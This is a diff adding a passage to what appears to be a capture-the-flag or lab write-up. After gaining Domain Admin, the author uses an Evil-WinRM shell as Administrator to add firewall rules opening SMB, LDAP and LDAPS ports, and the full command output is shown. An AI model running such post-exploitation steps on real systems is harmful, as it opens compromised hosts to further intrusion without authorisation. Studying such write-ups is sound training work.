@@ -320,3 +320,89 @@ SeDelegateSessionUserImpersonatePrivilege Obtain an impersonation token for anot
 
 Domain Admin!
 
+```python
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> New-NetFirewallRule -DisplayName "SMB" -Direction Inbound -Protocol TCP -LocalPort 445 -Action Allow
+
+
+Name                          : {f3e6e9e9-45a8-4588-ac6a-ff3acbe5c66a}
+DisplayName                   : SMB
+Description                   :
+DisplayGroup                  :
+Group                         :
+Enabled                       : True
+Profile                       : Any
+Platform                      : {}
+Direction                     : Inbound
+Action                        : Allow
+EdgeTraversalPolicy           : Block
+LooseSourceMapping            : False
+LocalOnlyMapping              : False
+Owner                         :
+PrimaryStatus                 : OK
+Status                        : The rule was parsed successfully from the store. (65536)
+EnforcementStatus             : NotApplicable
+PolicyStoreSource             : PersistentStore
+PolicyStoreSourceType         : Local
+RemoteDynamicKeywordAddresses : {}
+PolicyAppId                   :
+
+
+
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> New-NetFirewallRule -DisplayName "LDAP" -Direction Inbound -Protocol TCP -LocalPort 389 -Action Allow
+
+
+Name                          : {bccf293e-2c0e-4240-b14f-1866585527ef}
+DisplayName                   : LDAP
+Description                   :
+DisplayGroup                  :
+Group                         :
+Enabled                       : True
+Profile                       : Any
+Platform                      : {}
+Direction                     : Inbound
+Action                        : Allow
+EdgeTraversalPolicy           : Block
+LooseSourceMapping            : False
+LocalOnlyMapping              : False
+Owner                         :
+PrimaryStatus                 : OK
+Status                        : The rule was parsed successfully from the store. (65536)
+EnforcementStatus             : NotApplicable
+PolicyStoreSource             : PersistentStore
+PolicyStoreSourceType         : Local
+RemoteDynamicKeywordAddresses : {}
+PolicyAppId                   :
+
+
+
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> New-NetFirewallRule -DisplayName "LDAPS" -Direction Inbound -Protocol TCP -LocalPort 636 -Action Allow
+
+
+Name                          : {f6a3aafe-850e-4a0f-b7ea-18d5f995acb3}
+DisplayName                   : LDAPS
+Description                   :
+DisplayGroup                  :
+Group                         :
+Enabled                       : True
+Profile                       : Any
+Platform                      : {}
+Direction                     : Inbound
+Action                        : Allow
+EdgeTraversalPolicy           : Block
+LooseSourceMapping            : False
+LocalOnlyMapping              : False
+Owner                         :
+PrimaryStatus                 : OK
+Status                        : The rule was parsed successfully from the store. (65536)
+EnforcementStatus             : NotApplicable
+PolicyStoreSource             : PersistentStore
+PolicyStoreSourceType         : Local
+RemoteDynamicKeywordAddresses : {}
+PolicyAppId                   :
+
+
+
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> 
+```
+
+Now ill set the action to allow on the blocked ports
